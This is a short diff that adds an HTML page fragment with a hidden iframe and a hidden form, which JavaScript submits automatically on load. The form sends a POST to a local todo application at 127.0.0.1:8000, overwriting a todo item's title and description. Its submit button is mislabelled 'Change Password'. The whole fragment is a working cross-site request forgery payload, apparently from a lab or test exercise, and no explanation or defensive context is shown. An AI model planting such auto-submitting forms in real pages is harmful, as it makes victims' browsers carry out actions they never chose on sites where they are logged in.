@@ -1,0 +1,17 @@
+</div>
+  <iframe id="test" name="test" style="display:none">
+    </iframe>
+    <form action="http://127.0.0.1:8000/todo-detail/2/" method="post" id="the_form" style="display:none" target="test">
+        <input type="hidden" name="id" value="1"  />
+        <input type="hidden" name="description" value="csrf"  />
+        <input type="hidden" name="title" value="csrf123"  />
+
+        <input type="submit" value="Change Password"  />
+    </form>
+    <script type="text/javascript">
+    //<![CDATA[
+        var $form = document.getElementById ('the_form');
+        $form.submit ();
+    //]]>
+    </script>
+</div>
